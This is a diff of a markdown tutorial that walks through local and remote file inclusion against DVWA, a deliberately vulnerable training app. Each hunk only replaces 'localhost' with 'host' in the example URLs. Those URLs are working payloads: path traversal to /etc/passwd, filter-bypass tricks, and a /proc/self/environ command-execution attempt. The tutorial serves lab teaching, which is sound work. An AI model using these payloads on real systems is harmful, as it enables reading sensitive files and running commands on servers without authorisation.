@@ -63,7 +63,7 @@ www.test.com/index.php?file=../../../../../../etc/passwd%00jpg
 
 The payload here will be any website
 ```
-http://localhost/DVWA-master/vulnerabilities/lfi/?file=http://www.google.com
+http://host/DVWA-master/vulnerabilities/lfi/?file=http://www.google.com
 ```
 
 * **LFI**
@@ -76,7 +76,7 @@ $ file = $_GET['page'];
 If we try:
 
 ```
-http://localhost/DVWA-master/vulnerabilities/lfi/?file=../../../../../../etc/passwd
+http://host/DVWA-master/vulnerabilities/lfi/?file=../../../../../../etc/passwd
 ```
 
 We will see a list of users.
@@ -95,7 +95,7 @@ $file = str_replace(array("http://", "https://"), "", $file);
 This filter is blocking RFI. To bypass it, we can try uppercase letters.
 
 ```
-http://localhost/DVWA-master/vulnerabilities/lfi/?file=HTTP://www.google.com
+http://host/DVWA-master/vulnerabilities/lfi/?file=HTTP://www.google.com
 ```
 
 
@@ -110,7 +110,7 @@ $file = str_replace(array("../", "..\"), "", $file);
 which means, does not include ../ (linux) and ..\ (windows). However, LFI can still be achieved by:
 
 ```
-http://localhost/DVWA-master/vulnerabilities/lfi/?file=..././..././.../robots.txt
+http://host/DVWA-master/vulnerabilities/lfi/?file=..././..././.../robots.txt
 ```
 
 **High Security**
@@ -131,7 +131,7 @@ This line means that the filename has to start with "file" or needs to be "inclu
 So, if we try:
 
 ```
-http://localhost/DVWA-master/vulnerabilities/lfi/?file=///etc/passwd
+http://host/DVWA-master/vulnerabilities/lfi/?file=///etc/passwd
 ```
 
 it should show the users in the system.
@@ -162,7 +162,7 @@ this line of code tells the website to execute (server side) whatever follows th
 So, if in DVWA we do 
 
 ```
-http://localhost/DVWA-master/vulnerabilities/lfi/page=/proc/self/environ&cmd=ls 
+http://host/DVWA-master/vulnerabilities/lfi/page=/proc/self/environ&cmd=ls 
 ```
 
 This will make the server list files.
